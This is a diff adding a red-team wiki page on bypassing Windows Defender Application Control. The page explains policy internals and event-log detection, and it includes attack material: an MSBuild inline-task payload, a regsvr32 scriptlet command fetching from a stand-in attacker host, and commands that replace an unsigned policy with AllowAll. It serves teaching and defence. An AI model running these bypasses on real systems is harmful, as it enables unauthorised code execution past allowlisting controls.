@@ -1,13 +1,380 @@
 ---
 title: "Windows Defender Application Control (WDAC) Bypass"
-wip: true
-icon: Construction
+description: "App Control for Business: how policy enforcement works, where the gaps are, and how to operate around it"
 ---
 
 ## Theory
 
+**Windows Defender Application Control (WDAC)** - renamed **App Control for Business** - is Windows' policy-based code allowlisting feature. Instead of assuming code is trustworthy until antivirus says otherwise, App Control starts from "nothing runs unless a policy allows it". The decision is made by the **Code Integrity** subsystem in the kernel, not by a user-mode service, which is what separates it from [AppLocker](/redteam/evasion/applocker-bypass): WDAC covers kernel drivers and early boot, and it cannot simply be stopped like a service.
+
+That enforcement model is the reason WDAC is interesting offensively. You do not bypass it by corrupting memory; you bypass it by finding something the policy already trusts and making it execute your code.
+
+### What a policy contains
+
+A WDAC policy has two parts:
+
+* **Policy rules** - options that change how the policy behaves: audit vs enforce, whether user-mode code is covered (`Enabled:UMCI`), whether scripts are covered, whether unsigned policies are allowed, whether managed installers or the Intelligent Security Graph can authorize files, and so on.
+* **File rules** - the allow and deny conditions: hash, file name, file path, publisher, signed version, leaf/PCA certificate, WHQL, and related levels.
+
+Policies come in two formats:
+
+* **Single policy format** - one active policy, stored as `SiPolicy.p7b` in `C:\Windows\System32\CodeIntegrity\` and on the EFI System Partition under `\Microsoft\Boot\`.
+* **Multiple policy format** - one file per policy, stored as `{PolicyId}.cip` in `C:\Windows\System32\CodeIntegrity\CiPolicies\Active\` and on the EFI System Partition under `\Microsoft\Boot\CiPolicies\Active\`. Windows 10 1903 and later support multiple active policies; older builds were limited to 32 active policies, a limit removed by the April 2024 security update (except on Windows 11 21H2).
+
+**Base policies combine by intersection** - every base policy must allow the file. **Supplemental policies combine by union** - a supplemental policy can only widen what its base allows, and only if the base has the `Enabled:Allow Supplemental Policies` option. That asymmetry matters: a permissive supplemental policy is an allow-list expansion, not a second, independent policy.
+
+### How a file is evaluated
+
+The Code Integrity engine evaluates images in a fixed order and stops at the first match:
+
+```
+                     file about to load
+                             │
+                             ▼
+                 ┌───────────────────────┐
+                 │  explicit deny rule   │──── match ──► BLOCK
+                 └───────────┬───────────┘
+                             │ no match
+                             ▼
+                 ┌───────────────────────┐
+                 │  explicit allow rule  │──── match ──► RUN
+                 └───────────┬───────────┘
+                             │ no match
+                             ▼
+        ┌────────────────────────────────────────┐
+        │ managed installer / ISG origin claim   │──── match ──► RUN
+        └───────────────────┬────────────────────┘
+                            │ no match
+                            ▼
+                 ┌───────────────────────┐
+                 │  ISG reputation check │── known good ─► RUN
+                 └───────────┬───────────┘
+                             │ otherwise
+                             ▼
+                           BLOCK
+```
+
+Every bypass on this page is a gap in one of those four trust paths. Nothing here is a memory-corruption bug in Code Integrity.
+
+Common starting templates are **Default Windows** (trusts Windows and inbox apps), **Allow Microsoft** (trusts Microsoft-signed code), and **Signed and Reputable** (Microsoft-signed code plus ISG reputation). The template determines how large the trusted set is before any custom rule is written.
+
+### Enforcement modes
+
+* **Audit mode** (`Enabled:Audit Mode`, option 3) - the policy is evaluated and events are logged, but the file runs. Event **3076** records what *would have* been blocked.
+* **Enforced mode** - the audit option is removed. Event **3077** records the block.
+* **Policy loaded** - event **3099** records a policy activation and includes the policy options. Refreshes generate events **3095-3105**.
+
+Audit mode is not a no-op: if any user-mode policy enables UMCI, some script hosts and .NET dynamic-code hardening are enforced even in audit mode.
+
+### Rule levels and their weaknesses
+
+The rule level determines how much an attacker has to control in order to satisfy it:
+
+| Rule level | What it trusts | Offensive consequence |
+|---|---|---|
+| **Hash** | Exact Authenticode/PE hash | Strongest; any modification changes the hash |
+| **FileName** | `OriginalFileName` from the version resource by default | Deny rules can be evaded by editing the resource |
+| **FilePath** | A path, with a runtime check that only admins can write it | User-mode only; weaker than a signer rule |
+| **SignedVersion / Publisher / FilePublisher** | A signer and optional version | Anything signed by that publisher at or above the version is trusted |
+| **LeafCertificate / PcaCertificate** | A signing certificate or its CA | A compromised or shared signing key widens the set |
+| **WHQL / WHQLPublisher** | Microsoft's hardware certification | Mostly relevant to drivers |
+
+FilePath rules are explicitly not usable for kernel-mode code, and by default Code Integrity refuses a filepath rule whose path is writable by non-administrators. The `Disabled:Runtime FilePath Rule Protection` option (18) removes that check - a common reason path-rule deployments are weaker than they look.
+
+### Policy options that create attack surface
+
+* **`Enabled:UMCI`** (0) - extends the policy to user-mode code. Without it, the policy is a driver policy and user-mode executables are not covered.
+* **`Enabled:Unsigned System Integrity Policy`** (6) - allows the policy to remain unsigned. This is the default in many templates, and it means an administrator (or malware running as SYSTEM) can replace the policy with a more permissive one.
+* **`Disabled:Script Enforcement`** (11) - turns off script enforcement for PowerShell, `wscript.exe`, `cscript.exe`, `mshta.exe` and MSXML. Without script enforcement, a signed script host can still run an unsigned script.
+* **`Enabled:Managed Installer`** (13) - automatically allows files deployed by a trusted installer, based on an origin claim rather than the file's own signature.
+* **`Enabled:Intelligent Security Graph Authorization`** (14) - allows files Microsoft's cloud reputation service considers "known good".
+* **`Enabled:Allow Supplemental Policies`** (17) - lets supplemental policies widen the base policy.
+* **`Disabled:Runtime FilePath Rule Protection`** (18) - lets filepath rules point at user-writable locations.
+* **`Enabled:Dynamic Code Security`** (19) - extends enforcement to .NET assemblies and dynamically generated code. Without it, .NET is a large gap.
+
+### What WDAC does not do
+
+* It does not block **signed** code. A signed vulnerable driver, a signed application with a deserialization bug, or a signed Electron app that loads a native Node module are all trusted until a deny rule or the driver blocklist says otherwise. The [signature evasion](/redteam/evasion/signature-evasion) and [DLL hijacking](/redteam/privilege-escalation/windows/dll-hijacking) pages cover the code-trust side of the same problem.
+* It does not inspect **behavior**. Data-only kernel attacks, credential theft and lateral movement are outside its scope.
+* It does not cover **scripts** unless script enforcement is configured, and does not cover **.NET dynamic code** unless option 19 is set. When script enforcement is on, PowerShell runs disallowed scripts in [Constrained Language Mode](/redteam/evasion/powershell-constrained-language-mode-clm-bypass); CLM restricts the language, but it is not a sandbox.
+* It does not protect an **unsigned policy** from an administrator. Option 6 exists, and it is on by default in many templates.
+* It does not use **ISG** for kernel drivers: the ISG option explicitly does not authorize drivers, and filepath rules cannot authorize them either.
+* It is not a replacement for antivirus, EDR or [HVCI](/redteam/evasion/virtualization-based-security-vbs-bypass/hypervisor-protected-code-integrity-hvci-bypass). Microsoft's own documentation is explicit about this.
+
+<Callout type="info">
+
+A useful mental model: WDAC is an allowlist, and every allowlist has an owner. Your job is to find the entries the owner did not intend to grant - a broad publisher rule, a signed binary that loads code, a managed installer that trusts too much, or a policy that can be replaced because it was never signed.
+
+</Callout>
+
 ## Practice
+
+### Enumeration
+
+Start by determining whether a policy is actually enforced, what it covers, and whether it is signed.
+
+<Tabs items={['CiTool', 'PowerShell', 'Files and logs']}>
+<Tab value="CiTool">
+
+`CiTool.exe` is included in Windows 11 22H2 and Windows Server 2025 and later.
+
+```powershell
+# List every policy, active or not
+CiTool.exe -lp
+
+# Machine-readable form
+CiTool.exe -lp -json | ConvertFrom-Json |
+  Select-Object -ExpandProperty Policies |
+  Select-Object PolicyID, BasePolicyID, FriendlyName, IsEnforced, IsSigned, IsSystemPolicy
+```
+
+Important fields:
+
+* `IsEnforced` - whether the policy is active.
+* `IsSigned` - whether the policy carries a valid signature. An unsigned enforced policy is a tampering target.
+* `IsSystemPolicy` - `true` for Windows-managed policies such as the vulnerable driver blocklist. Do not remove or modify these; they are part of the OS.
+* `FriendlyName` / `PolicyID` - identify the policy to correlate with the XML and event log.
+
+</Tab>
+
+<Tab value="PowerShell">
+
+```powershell
+Get-CimInstance -ClassName Win32_DeviceGuard `
+  -Namespace root\Microsoft\Windows\DeviceGuard |
+  Select-Object VirtualizationBasedSecurityStatus,
+                SecurityServicesRunning,
+                CodeIntegrityPolicyEnforcementStatus,
+                UsermodeCodeIntegrityPolicyEnforcementStatus
+```
+
+* `CodeIntegrityPolicyEnforcementStatus`: `0` = off, `1` = audit, `2` = enforced (kernel policy).
+* `UsermodeCodeIntegrityPolicyEnforcementStatus`: the same scale for a user-mode WDAC policy.
+
+A host can have an enforced kernel policy and no user-mode policy, or the reverse. Check both.
+
+</Tab>
+
+<Tab value="Files and logs">
+
+Policy locations:
+
+```text
+C:\Windows\System32\CodeIntegrity\CiPolicies\Active\{PolicyId}.cip   # multiple policy format
+C:\Windows\System32\CodeIntegrity\SiPolicy.p7b                       # single policy format
+\EFI\Microsoft\Boot\CiPolicies\Active\{PolicyId}.cip                 # EFI copy
+\EFI\Microsoft\Boot\SiPolicy.p7b
+```
+
+The CodeIntegrity event log is the ground truth:
+
+```powershell
+Get-WinEvent -LogName 'Microsoft-Windows-CodeIntegrity/Operational' -MaxEvents 50 |
+  Where-Object Id -in 3076,3077,3089,3099 |
+  Format-Table TimeCreated, Id, Message -Wrap
+```
+
+* **3076** - audit-mode "would have blocked".
+* **3077** - enforced block.
+* **3089** - signature detail for a block; correlate by `Correlation ActivityID`.
+* **3099** - a policy was loaded, with its options in the event details.
+
+</Tab>
+</Tabs>
+
+### Trusted binary proxy execution
+
+WDAC trusts signed binaries. Many signed Windows binaries are designed to load code: compilers, installers, script hosts, and management tools. If the policy allows the binary and does not close the specific code-loading path, the binary becomes the bypass.
+
+This technique family is **signed binary proxy execution** (MITRE ATT&CK T1218) and its catalog is [LOLBAS](https://lolbas-project.github.io/). The book's [PowerShell-free execution](/redteam/weapon/code-execution/whithout-powershell) page covers the same idea from the execution side. The classic candidates against App Control are:
+
+| Signed binary | Execution primitive | What the policy must fail to block |
+|---|---|---|
+| [`MSBuild.exe`](/redteam/weapon/code-execution/msbuild) | `CodeTaskFactory` compiles C# in-process | MSBuild allowed; .NET dynamic code not enforced |
+| `InstallUtil.exe` | Abuses `NetDataContractSerializer` on `.InstallState` to load a .NET assembly | Assembly allowed, or dynamic code not enforced |
+| [`regsvr32.exe`](/redteam/weapon/code-execution/regsrv32) | Scriptlet COM (`scrobj.dll`) | Script enforcement not covering the scriptlet path |
+| [`mshta.exe`](/redteam/weapon/code-execution/mshta) | HTA / VBScript / JScript | Script enforcement not covering HTA |
+| [`wmic.exe`](/redteam/weapon/code-execution/wmic) | XSL transform | WMIC allowed and XSL processing not blocked |
+| [`CMSTP.exe`](/redteam/weapon/code-execution/cmstp) | INF-based execution / COM scriptlet | CMSTP allowed and the profile path is reachable |
+| `rundll32.exe` | Calls an exported DLL function | The target DLL is allowed |
+
+A minimal MSBuild inline task looks like this:
+
+```xml
+<Project ToolsVersion="4.0" xmlns="http://schemas.microsoft.com/developer/msbuild/2003">
+  <Target Name="Run">
+    <Payload />
+  </Target>
+  <UsingTask TaskName="Payload" TaskFactory="CodeTaskFactory"
+             AssemblyFile="$(MSBuildToolsPath)\Microsoft.Build.Tasks.v4.0.dll">
+    <Task>
+      <Code Type="Class" Language="cs">
+        <![CDATA[
+        using System.Diagnostics;
+        using Microsoft.Build.Framework;
+        using Microsoft.Build.Utilities;
+
+        public class Payload : Task {
+          public override bool Execute() {
+            Process.Start("calc.exe");
+            return true;
+          }
+        }
+        ]]>
+      </Code>
+    </Task>
+  </UsingTask>
+</Project>
+```
+
+```cmd
+C:\Windows\Microsoft.NET\Framework64\v4.0.30319\MSBuild.exe C:\path\to\payload.xml
+```
+
+The scriptlet route is shorter:
+
+```cmd
+regsvr32.exe /s /n /u /i:http://attacker.example/scrobj.sct scrobj.dll
+```
+
+<Callout type="warn">
+
+These are not universal WDAC bypasses. Microsoft's **recommended block rules** deny many of these binaries by name (using the `OriginalFileName` metadata), and `Enabled:Dynamic Code Security` closes the .NET path. The technique only works when the specific binary and code-loading path are still allowed - which is exactly what enumeration is for.
+
+</Callout>
+
+Microsoft maintains its own list of these applications in [Applications that can bypass App Control and how to block them](https://learn.microsoft.com/en-us/windows/security/application-security/application-control/app-control-for-business/design/applications-that-can-bypass-appcontrol). The documentation is explicit that "certain software applications may allow other code to run by design", and the accompanying deny policy covers `msbuild.exe`, `installutil.exe`, `mshta.exe`, `wmic.exe`, `dotnet.exe`, `cscript.exe`, `wscript.exe` and several debuggers. It also demonstrates the next problem: many of the rules match the PE `OriginalFileName` version-resource attribute (the policy uses hashes for some entries), not the on-disk name, and that attribute can be edited with a resource editor. A file-name deny rule is a speed bump, not a security boundary; hash, signer and file-attribute rules are stronger.
+
+The InstallUtil row is worth expanding because it is not a simple load. James Forshaw's classic technique abuses `InstallUtil.exe`'s use of `NetDataContractSerializer` on a `<AssemblyName>.InstallState` file: a crafted serialized object graph triggers a gadget that loads an assembly from a byte array, all inside the signed `InstallUtil.exe` process. The payload never needs its own signed executable.
+
+### Policy tampering: unsigned policies
+
+If the active policy was deployed without signing, the policy is just a file with an administrator-writable ACL. Replacing it with a permissive policy - or removing it - effectively disables App Control. The reverse technique, deploying a WDAC policy so an EDR driver is blocked at boot, is covered on [WDAC: Killing EDR](/redteam/evasion/endpoint-detection-respons-edr-bypass/windows-defender-application-control-wdac-killing-edr).
+
+<Tabs items={['Replace with AllowAll', 'Remove the policy']}>
+<Tab value="Replace with AllowAll">
+
+Windows ships an `AllowAll` template at `C:\Windows\Schemas\CodeIntegrity\ExamplePolicies\AllowAll.xml`. Convert it to the binary policy format and place it in the active policy directory:
+
+```powershell
+# Build a permissive .cip from the inbox template
+ConvertFrom-CIPolicy -XmlFilePath "C:\Windows\Schemas\CodeIntegrity\ExamplePolicies\AllowAll.xml" `
+                     -BinaryFilePath "C:\Windows\Temp\AllowAll.cip"
+
+# The destination filename must be the policy's <PolicyId> GUID
+Copy-Item "C:\Windows\Temp\AllowAll.cip" `
+          "C:\Windows\System32\CodeIntegrity\CiPolicies\Active\{PolicyId}.cip" -Force
+
+# Refresh; some changes only take effect after a reboot
+CiTool.exe -r
+```
+
+This requires that the existing policy is unsigned, that the new policy does not conflict with a signed base policy, and that no UEFI lock, Secure Boot policy or ESP copy reasserts the old policy at boot. If the active policy is signed, Windows ignores an unsigned replacement.
+
+</Tab>
+
+<Tab value="Remove the policy">
+
+```powershell
+CiTool.exe -lp
+CiTool.exe -rp {PolicyId}
+CiTool.exe -r
+```
+
+Removing a signed policy is deliberately guarded: it requires a correctly signed replacement with the same `PolicyID`, a version greater than or equal to the current one, and a signer in the policy's `UpdatePolicySigners` section - followed by a reboot. Deleting a boot-critical policy can also make the host unbootable. Windows-managed policies (`IsSystemPolicy = true`) must not be touched. The supported removal path is documented under *disable App Control policies*, and it is not a one-line remote attack.
+
+</Tab>
+</Tabs>
+
+<Callout type="warn">
+
+Policy tampering is an administrator-level technique with a real chance of bricking the host. In a signed-policy deployment the policy files also live on the EFI System Partition, outside the normal Windows filesystem permissions, and a signed policy cannot be replaced by an unsigned one. Check `IsSigned` before planning anything.
+
+</Callout>
+
+### Supplemental policy abuse
+
+Supplemental policies exist to widen a base policy - for example, to allow a department's line-of-business app without editing the base. Because base + supplemental combine by **union**, a supplemental policy that allows more than intended is a direct allowlist expansion.
+
+The prerequisites are the interesting part:
+
+* The base policy must have `Enabled:Allow Supplemental Policies` (option 17).
+* If the base policy is signed, the supplemental policy must be signed by a certificate in the base policy's `SupplementalPolicySigners` section.
+* If the base policy is unsigned, an administrator can add a supplemental policy without a key.
+
+A misconfigured signer rule - for example, trusting a CA that issues certificates too broadly, or trusting a publisher whose signing process can be influenced - turns this into an attack path. Enumerate the active policies and their signing requirements before assuming a supplemental policy is deployable.
+
+### Managed installer and ISG origin claims
+
+Two policy options let files be trusted based on **where they came from** rather than what they are:
+
+* **Managed Installer** (option 13) - files written by a trusted deployment tool (Intune, Configuration Manager, or a custom managed installer) receive the origin claim `$KERNEL.SMARTLOCKER.ORIGINCLAIM`. The trust is inherited through the installer's process tree, ends when that tree ends, and is only honored on the Windows OS volume.
+* **Intelligent Security Graph** (option 14) - files that are not explicitly allowed or denied are checked against Microsoft's cloud reputation. A "known good" result writes the same kind of origin claim, and an installer's reputation can propagate to the files it writes.
+
+Both are administrative shortcuts, and both have documented trust weaknesses:
+
+* A managed installer is trusted by **identity**, not by what it installs. If an attacker can make the managed installer deploy their payload - or can run as the managed installer - the resulting file is allowed. This is an administrator-level primitive, not a privilege escalation.
+* The ISG is heuristic. Microsoft's own documentation warns that **a process running with kernel privileges can set the ISG extended file attribute and make a binary appear to have known-good reputation**. That turns a kernel read/write primitive - for example from [BYOVD](/redteam/evasion/endpoint-detection-respons-edr-bypass/bring-your-own-vulnerable-driver-byovd) - into a WDAC allow.
+* The ISG does not authorize kernel-mode drivers at all; drivers need explicit rules.
+
+### Signed vulnerable drivers
+
+WDAC's kernel-mode default is to allow any driver with a valid signature. It does not block a signed driver with a vulnerable IOCTL unless the driver is on the Microsoft blocklist or an explicit deny rule. That makes [BYOVD](/redteam/evasion/endpoint-detection-respons-edr-bypass/bring-your-own-vulnerable-driver-byovd) a WDAC bypass path with a long track record: the driver is trusted, the vulnerability is in its IOCTL handler, and the resulting kernel primitive can disable EDR, forge an origin claim, or perform a data-only attack.
+
+The combination to check is:
+
+1. Is a kernel WDAC policy enforced? (`CodeIntegrityPolicyEnforcementStatus = 2`.)
+2. Is HVCI running? (`SecurityServicesRunning` contains `2`.) HVCI adds W^X and, on supported builds, the driver blocklist.
+3. Is the candidate driver on the current blocklist? Check the [Microsoft recommended driver block rules](https://learn.microsoft.com/en-us/windows/security/application-security/application-control/app-control-for-business/design/microsoft-recommended-driver-block-rules) and the CodeIntegrity log for a prior block.
+
+### Other trust gaps
+
+* **Signed apps that load plugins.** A trusted signed application may load a signed native module or script from a location an attacker can influence. IBM X-Force documented this with Electron applications and Node `.node` modules: the host is trusted, the module is signed or accepted, and the code runs inside the trusted process. The same pattern applies to any signed application with an extensible plugin model. For the DLL variant, see [DLL hijacking](/redteam/privilege-escalation/windows/dll-hijacking) and [Windows library files](/redteam/weapon/code-execution/windows-library-files); for the in-memory variant, see [reflective DLL injection](/redteam/weapon/code-and-process-injection/reflective-dll-injection).
+* **.NET dynamic code.** Without `Enabled:Dynamic Code Security` (option 19), .NET can load assemblies and generate code that the policy never evaluated. This is the gap that makes `MSBuild.exe` and `InstallUtil.exe` interesting.
+* **Script hosts.** Without script enforcement, PowerShell, WSH, MSHTA and MSXML are interpreters that turn text into execution. WDAC's script enforcement is what closes this; when it is off, the policy covers PE files only.
+* **FilePath rules.** A path rule is only as strong as the ACL on the path, and the runtime admin-writeable check can be disabled with option 18. Kernel code cannot be authorized by a path rule at all.
+* **Offline access.** If Secure Boot, BitLocker and a UEFI lock are absent, an attacker with physical access can mount the EFI System Partition or the OS volume and replace the policy. That is outside the runtime threat model, but it is the reason policy signing and UEFI locking exist.
+* **Engine bugs.** The policy engine itself has had version-specific bypasses. [CVE-2025-33069](https://nvd.nist.gov/vuln/detail/CVE-2025-33069) (June 2025) was an App Control for Business signature-verification bypass affecting Windows 11 24H2 and Windows Server 2025; it was fixed in the June 2025 cumulative update (KB5060842) and had no known exploitation at publication. A patched host is not a permanent bypass, and an unpatched host may be vulnerable to an engine bug rather than a policy gap.
+
+## Detection
+
+| Indicator | Source |
+|---|---|
+| A file was blocked by an enforced policy | CodeIntegrity/Operational event **3077** |
+| A file would have been blocked in audit mode | CodeIntegrity/Operational event **3076** |
+| Signature details for a block | CodeIntegrity/Operational event **3089** (correlate by ActivityID) |
+| Driver failed policy / signature checks | **3004**, **3010**, **3023**, **3033**; **3082** for a non-WHQL driver in audit mode |
+| HVCI-specific policy failure | **3111**; page-hash failure under HVCI: **3074** |
+| A policy was loaded or refreshed | **3099** (loaded, with options); **3095-3105** (refresh lifecycle) |
+| Script, MSI or COM object blocked | AppLocker/MSI and Script events **8028**, **8029**, **8036**, **8038**, **8039**, **8040** |
+| Managed installer / ISG evaluation | **3088**, **3090**, **3091**, **3092** (diagnostic); AppLocker **8002** with `PolicyName = MANAGEDINSTALLER` |
+| Policy file written or replaced | Sysmon event **11** (FileCreate) for `CiPolicies\Active\*.cip` or `SiPolicy.p7b`; Security **4688** / Sysmon **1** for `CiTool.exe -up` / `-rp` |
+| Suspicious proxy execution | Sysmon **1** for `msbuild.exe`, `installutil.exe`, `regsvr32.exe`, `mshta.exe`, `wmic.exe` with unusual command lines |
+| Driver loaded under a WDAC policy | Sysmon **6**; Security **7045** with a driver service path |
+| Origin-claim abuse | ISG/managed-installer diagnostic events; kernel telemetry for EA writes (EDR) |
+
+<Callout type="info">
+
+The CodeIntegrity log only tells you what the policy *decided*. It does not tell you whether the binary that ran was malicious. Correlate **3077** blocks with the process that attempted the load, and treat a sudden absence of events from a security product as a signal in itself - an attacker who successfully forges an origin claim or removes a policy generates no new block events.
+
+</Callout>
 
 ## Resources
 
-<ResourceCard href="https://www.ninjaone.com/blog/understanding-windows-defender-application-control-wdac/" title="What is Windows Defender Application Control (WDAC)? | NinjaOne" description="www.ninjaone.com" icon="/assets/favicons/www.ninjaone.com.png" />
+<ResourceCard href="https://learn.microsoft.com/en-us/windows/security/application-security/application-control/app-control-for-business/appcontrol" title="App Control for Business | Microsoft Learn" description="learn.microsoft.com" />
+<ResourceCard href="https://learn.microsoft.com/en-us/windows/security/application-security/application-control/app-control-for-business/design/select-types-of-rules-to-create" title="Understand App Control for Business policy rules and file rules | Microsoft Learn" description="learn.microsoft.com" />
+<ResourceCard href="https://learn.microsoft.com/en-us/windows/security/application-security/application-control/app-control-for-business/operations/event-id-explanations" title="Understanding App Control event IDs | Microsoft Learn" description="learn.microsoft.com" />
+<ResourceCard href="https://learn.microsoft.com/en-us/windows/security/application-security/application-control/app-control-for-business/operations/citool-commands" title="Managing CI policies and tokens with CiTool | Microsoft Learn" description="learn.microsoft.com" />
+<ResourceCard href="https://learn.microsoft.com/en-us/windows/security/application-security/application-control/app-control-for-business/design/use-appcontrol-with-intelligent-security-graph" title="Authorize reputable apps with the Intelligent Security Graph | Microsoft Learn" description="learn.microsoft.com" />
+<ResourceCard href="https://learn.microsoft.com/en-us/windows/security/application-security/application-control/app-control-for-business/design/microsoft-recommended-driver-block-rules" title="Microsoft recommended driver block rules | Microsoft Learn" description="learn.microsoft.com" />
+<ResourceCard href="https://learn.microsoft.com/en-us/windows/security/application-security/application-control/app-control-for-business/design/applications-that-can-bypass-appcontrol" title="Applications that can bypass App Control and how to block them | Microsoft Learn" description="learn.microsoft.com" />
+<ResourceCard href="https://lolbas-project.github.io/" title="LOLBAS - Living Off The Land Binaries, Scripts and Libraries" description="lolbas-project.github.io" />
+<ResourceCard href="https://github.com/bohops/UltimateWDACBypassList" title="UltimateWDACBypassList | bohops" description="github.com" />
+<ResourceCard href="https://www.ibm.com/think/x-force/bypassing-windows-defender-application-control-loki-c2" title="Bypassing Windows Defender Application Control with Loki C2 | IBM X-Force" description="www.ibm.com" />
+<ResourceCard href="https://www.appcontrol.ai/post/signed-trusted-abused-making-sense-of-wdac-s-recommended-block-rules" title="Signed, Trusted, Abused: Making Sense of WDAC's Recommended Block Rules" description="www.appcontrol.ai" />
+<ResourceCard href="https://nvd.nist.gov/vuln/detail/CVE-2025-33069" title="CVE-2025-33069 - App Control for Business security feature bypass | NVD" description="nvd.nist.gov" />
+
+<Card href="/redteam/evasion/endpoint-detection-respons-edr-bypass/bring-your-own-vulnerable-driver-byovd" title="Bring Your Own Vulnerable Driver (BYOVD)" />
+<Card href="/redteam/evasion/endpoint-detection-respons-edr-bypass/windows-defender-application-control-wdac-killing-edr" title="Windows Defender Application Control (WDAC): Killing EDR" />
+<Card href="/redteam/evasion/virtualization-based-security-vbs-bypass/hypervisor-protected-code-integrity-hvci-bypass" title="Hypervisor-Protected Code Integrity (HVCI) Bypass" />
+<Card href="/redteam/evasion/powershell-constrained-language-mode-clm-bypass" title="PowerShell Constrained Language Mode (CLM) Bypass" />
